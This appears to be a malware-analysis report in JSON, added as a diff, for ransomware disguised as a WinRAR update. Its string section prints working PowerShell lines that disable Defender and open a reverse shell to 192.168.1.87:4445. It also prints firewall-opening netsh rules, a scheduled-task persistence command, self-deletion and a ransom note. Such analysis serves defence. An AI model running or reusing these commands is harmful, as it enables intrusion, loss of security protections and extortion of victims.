@@ -1,0 +1,342 @@
+{
+ "file": "WinRarUpdate.exe.MALWARE-EVIDENCE-DO-NOT-RUN",
+ "size": 4255744,
+ "sha256": "8166b83c45ad29f3cf92a48298ed74b447f638981a86d8b1f869b855571f84e6",
+ "machine": "0x8664",
+ "pe32plus": true,
+ "timestamp_utc": 1795859640,
+ "sections": [
+  {
+   "name": ".text",
+   "va": 4096,
+   "vsize": 35328,
+   "raw": 1024,
+   "rsize": 35328,
+   "entropy": 6.209
+  },
+  {
+   "name": ".data",
+   "va": 40960,
+   "vsize": 4204160,
+   "raw": 36352,
+   "rsize": 4204544,
+   "entropy": 7.959
+  },
+  {
+   "name": ".rdata",
+   "va": 4247552,
+   "vsize": 5912,
+   "raw": 4240896,
+   "rsize": 6144,
+   "entropy": 5.134
+  },
+  {
+   "name": ".pdata",
+   "va": 4255744,
+   "vsize": 1284,
+   "raw": 4247040,
+   "rsize": 1536,
+   "entropy": 3.913
+  },
+  {
+   "name": ".xdata",
+   "va": 4259840,
+   "vsize": 1152,
+   "raw": 4248576,
+   "rsize": 1536,
+   "entropy": 3.531
+  },
+  {
+   "name": ".bss",
+   "va": 4263936,
+   "vsize": 2960,
+   "raw": 0,
+   "rsize": 0,
+   "entropy": 0.0
+  },
+  {
+   "name": ".idata",
+   "va": 4268032,
+   "vsize": 3188,
+   "raw": 4250112,
+   "rsize": 3584,
+   "entropy": 4.094
+  },
+  {
+   "name": ".tls",
+   "va": 4272128,
+   "vsize": 16,
+   "raw": 4253696,
+   "rsize": 512,
+   "entropy": -0.0
+  },
+  {
+   "name": ".rsrc",
+   "va": 4276224,
+   "vsize": 576,
+   "raw": 4254208,
+   "rsize": 1024,
+   "entropy": 3.472
+  },
+  {
+   "name": ".reloc",
+   "va": 4280320,
+   "vsize": 132,
+   "raw": 4255232,
+   "rsize": 512,
+   "entropy": 1.655
+  }
+ ],
+ "imports": {
+  "ADVAPI32.dll": [
+   "CryptAcquireContextW",
+   "CryptDecrypt",
+   "CryptDestroyKey",
+   "CryptImportKey",
+   "CryptReleaseContext",
+   "CryptSetKeyParam",
+   "RegCloseKey",
+   "RegOpenKeyExA",
+   "RegSetValueExA"
+  ],
+  "KERNEL32.dll": [
+   "CloseHandle",
+   "CopyFileA",
+   "CreateFileA",
+   "CreateThread",
+   "DeleteCriticalSection",
+   "EnterCriticalSection",
+   "FindClose",
+   "FindFirstFileA",
+   "FindNextFileA",
+   "GetCPInfo",
+   "GetEnvironmentVariableA",
+   "GetFileSize",
+   "GetLastError",
+   "GetModuleFileNameA",
+   "GetModuleHandleA",
+   "GetProcAddress",
+   "GetStartupInfoA",
+   "GetTempPathA",
+   "InitializeCriticalSection",
+   "IsDBCSLeadByte",
+   "LeaveCriticalSection",
+   "MoveFileA",
+   "MultiByteToWideChar",
+   "ReadFile",
+   "SetFilePointer",
+   "SetUnhandledExceptionFilter",
+   "Sleep",
+   "TlsGetValue",
+   "VirtualAlloc",
+   "VirtualProtect",
+   "VirtualQuery",
+   "WaitForSingleObject",
+   "WideCharToMultiByte",
+   "WinExec",
+   "WriteFile"
+  ],
+  "msvcrt.dll": [
+   "__C_specific_handler",
+   "___lc_codepage_func",
+   "___mb_cur_max_func",
+   "__getmainargs",
+   "__initenv",
+   "__iob_func",
+   "__set_app_type",
+   "__setusermatherr",
+   "_acmdln",
+   "_amsg_exit",
+   "_cexit",
+   "_commode",
+   "_errno",
+   "_fmode",
+   "_initterm",
+   "_stricmp",
+   "abort",
+   "atexit",
+   "calloc",
+   "exit",
+   "fflush",
+   "fprintf",
+   "fputc",
+   "free",
+   "getenv",
+   "localeconv",
+   "malloc",
+   "memcpy",
+   "setvbuf",
+   "signal",
+   "strcmp",
+   "strerror",
+   "strlen",
+   "strncmp",
+   "strstr",
+   "vfprintf",
+   "wcslen"
+  ],
+  "SHELL32.dll": [
+   "ShellExecuteA"
+  ],
+  "USER32.dll": [
+   "MessageBoxA"
+  ]
+ },
+ "resources": [
+  {
+   "type": "MANIFEST",
+   "name": 1,
+   "size": 481,
+   "entropy": 4.946,
+   "starts_MZ": false
+  }
+ ],
+ "overlay_bytes": 0,
+ "string_hits": {
+  "MpPreference": [
+   "powershell.exe -WindowStyle Hidden -ExecutionPolicy Bypass -Command \"Set-MpPreference -DisableRealtimeMonitoring $true; Set-MpPreference -DisableIOAVProtection $true; Set-MpPreference -DisableScriptScanning $true\""
+  ],
+  "Downloads": [
+   "%s\\Downloads",
+   "All your files and folders in the Downloads folder have been fully encrypted!",
+   "Downloads",
+   "The Downloads folder and subfolders have been fully encrypted!"
+  ],
+  "APPDATA": [
+   "APPDATA"
+  ],
+  "WinRarUpdate": [
+   "%s\\Microsoft\\Windows\\WinRarUpdate.exe",
+   "WinRarUpdate"
+  ],
+  "timeout": [
+   "cmd.exe /c timeout /t 2 /nobreak >nul & del \"%s\""
+  ],
+  "del ": [
+   "cmd.exe /c timeout /t 2 /nobreak >nul & del \"%s\""
+  ],
+  ".locked": [
+   "%s.locked",
+   ".locked"
+  ],
+  "README": [
+   "%s\\README_Black_Eagle.txt",
+   "README",
+   "ReadMe.txt"
+  ],
+  "Black_Eagle": [
+   "%s\\README_Black_Eagle.txt"
+  ],
+  "netsh": [
+   "netsh advfirewall firewall add rule name=\"WinRAR Application\" program=\"%s\" action=allow dir=in",
+   "netsh advfirewall firewall add rule name=\"Windows Telemetry\" protocol=TCP dir=out remoteport=4445 action=allow enable=yes profile=any",
+   "netsh advfirewall firewall add rule name=\"Windows Update Service\" protocol=TCP dir=in localport=4444 action=allow enable=yes profile=any",
+   "netsh advfirewall firewall add rule name=\"Windows Update Service\" protocol=TCP dir=out remoteport=4444 action=allow enable=yes profile=any"
+  ],
+  "schtasks": [
+   "schtasks /create /tn \"WindowsRarUpdate\" /tr \"%s\" /sc onlogon /rl HIGHEST /f"
+  ],
+  "CurrentVersion\\Run": [
+   "Software\\Microsoft\\Windows\\CurrentVersion\\Run"
+  ],
+  "HIGHEST": [
+   "schtasks /create /tn \"WindowsRarUpdate\" /tr \"%s\" /sc onlogon /rl HIGHEST /f"
+  ],
+  "TCPClient": [
+   "powershell.exe -WindowStyle Hidden -ExecutionPolicy Bypass -Command \"while($true){try{$c=New-Object Net.Sockets.TCPClient('192.168.1.87',4445);$s=$c.GetStream();[byte[]]$b=0..65535|%%{0};while(($i=$s.Read($b,0,$b.Length))-ne 0){$d=([text.encoding]::ASCII).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$rb=([text.encoding]::ASCII).GetBytes($r);$s.Write($rb,0,$rb.Length);$s.Flush()}$c.Close()}catch{};Start-Sleep 30}\""
+  ],
+  "192.168.": [
+   "powershell.exe -WindowStyle Hidden -ExecutionPolicy Bypass -Command \"while($true){try{$c=New-Object Net.Sockets.TCPClient('192.168.1.87',4445);$s=$c.GetStream();[byte[]]$b=0..65535|%%{0};while(($i=$s.Read($b,0,$b.Length))-ne 0){$d=([text.encoding]::ASCII).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$rb=([text.encoding]::ASCII).GetBytes($r);$s.Write($rb,0,$rb.Length);$s.Flush()}$c.Close()}catch{};Start-Sleep 30}\""
+  ],
+  "4444": [
+   "-....39330/0330/0333344441",
+   "24444",
+   ":;;;;;;;;]b@@ts@@@===U43544445O7<@@@@@@@Zb",
+   "netsh advfirewall firewall add rule name=\"Windows Update Service\" protocol=TCP dir=in localport=4444 action=allow enable=yes profile=any",
+   "netsh advfirewall firewall add rule name=\"Windows Update Service\" protocol=TCP dir=out remoteport=4444 action=allow enable=yes profile=any"
+  ],
+  "4445": [
+   ":;;;;;;;;]b@@ts@@@===U43544445O7<@@@@@@@Zb",
+   "netsh advfirewall firewall add rule name=\"Windows Telemetry\" protocol=TCP dir=out remoteport=4445 action=allow enable=yes profile=any",
+   "powershell.exe -WindowStyle Hidden -ExecutionPolicy Bypass -Command \"while($true){try{$c=New-Object Net.Sockets.TCPClient('192.168.1.87',4445);$s=$c.GetStream();[byte[]]$b=0..65535|%%{0};while(($i=$s.Read($b,0,$b.Length))-ne 0){$d=([text.encoding]::ASCII).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$rb=([text.encoding]::ASCII).GetBytes($r);$s.Write($rb,0,$rb.Length);$s.Flush()}$c.Close()}catch{};Start-Sleep 30}\""
+  ],
+  "VirtualAlloc": [
+   "VirtualAlloc"
+  ],
+  "VirtualProtect": [
+   "  VirtualProtect failed with code 0x%x",
+   "VirtualProtect"
+  ],
+  "CreateThread": [
+   "CreateThread",
+   "CreateThread failed"
+  ],
+  "CreateFileA": [
+   "CreateFileA"
+  ],
+  "MessageBox": [
+   "MessageBoxA",
+   "MessageBoxW"
+  ],
+  "Crypt": [
+   "All your files and folders in the Downloads folder have been fully encrypted!",
+   "Cannot create folder %sDCRC failed in the encrypted file %s. Corrupt file or wrong password.",
+   "Crypt32.dll",
+   "CryptAcquireContextW",
+   "CryptDecrypt",
+   "CryptDestroyKey",
+   "CryptImportKey",
+   "CryptProtectMemory",
+   "CryptProtectMemory failed",
+   "CryptReleaseContext",
+   "CryptSetKeyParam",
+   "CryptUnprotectMemory",
+   "CryptUnprotectMemory failed",
+   "The Downloads folder and subfolders have been fully encrypted!",
+   "To get the decryption key, contact: BlackEagle@gmail.com immediately."
+  ],
+  "winrar": [
+   "     <li> The unmodified installation file of WinRAR must be provided pure",
+   "    Neither RAR binary code, WinRAR binary code, UnRAR source",
+   "    by third parties. Please read \"Acknowledgments\" help file topic for WinRAR",
+   "  <assemblyIdentity version=\"1.0.0.0\" processorArchitecture=\"*\" name=\"WinRAR_Update\" type=\"win32\"/>",
+   "  <b>This is a trial version of WinRAR archiver.</b>",
+   "  name=\"WinRAR SFX\"",
+   "%s\\Microsoft\\Windows\\WinRarUpdate.exe",
+   "%swinrar-x64-701.exe",
+   "<description>WinRAR SFX module</description>",
+   "CMT; WinRAR",
+   "D:\\Projects\\WinRAR\\sfx\\setup\\build\\sfxrar64\\Release\\sfxrar.pdb",
+   "Path=WinRAR",
+   "Software\\WinRAR SFX",
+   "The following agreement regarding RAR (and its Windows version - WinRAR)",
+   "Title=WinRAR 7.01"
+  ],
+  "Temp": [
+   ".rartemp",
+   "Extracting files to %s folder$Extracting files to temporary folder",
+   "GetTempPathA",
+   "GetTempPathW",
+   "TempMode",
+   "s:IDS_EXTRFILESTOTEMP"
+  ],
+  "powershell": [
+   "powershell.exe -WindowStyle Hidden -ExecutionPolicy Bypass -Command \"Set-MpPreference -DisableRealtimeMonitoring $true; Set-MpPreference -DisableIOAVProtection $true; Set-MpPreference -DisableScriptScanning $true\"",
+   "powershell.exe -WindowStyle Hidden -ExecutionPolicy Bypass -Command \"while($true){try{$c=New-Object Net.Sockets.TCPClient('192.168.1.87',4445);$s=$c.GetStream();[byte[]]$b=0..65535|%%{0};while(($i=$s.Read($b,0,$b.Length))-ne 0){$d=([text.encoding]::ASCII).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$rb=([text.encoding]::ASCII).GetBytes($r);$s.Write($rb,0,$rb.Length);$s.Flush()}$c.Close()}catch{};Start-Sleep 30}\""
+  ],
+  "iex": [
+   "V$IEX",
+   "g~IEx",
+   "powershell.exe -WindowStyle Hidden -ExecutionPolicy Bypass -Command \"while($true){try{$c=New-Object Net.Sockets.TCPClient('192.168.1.87',4445);$s=$c.GetStream();[byte[]]$b=0..65535|%%{0};while(($i=$s.Read($b,0,$b.Length))-ne 0){$d=([text.encoding]::ASCII).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$rb=([text.encoding]::ASCII).GetBytes($r);$s.Write($rb,0,$rb.Length);$s.Flush()}$c.Close()}catch{};Start-Sleep 30}\""
+  ],
+  "ShellExecute": [
+   "ShellExecuteA",
+   "ShellExecuteExW"
+  ],
+  "FindFirstFile": [
+   "FindFirstFileA",
+   "FindFirstFileExW",
+   "FindFirstFileW"
+  ]
+ }
+}
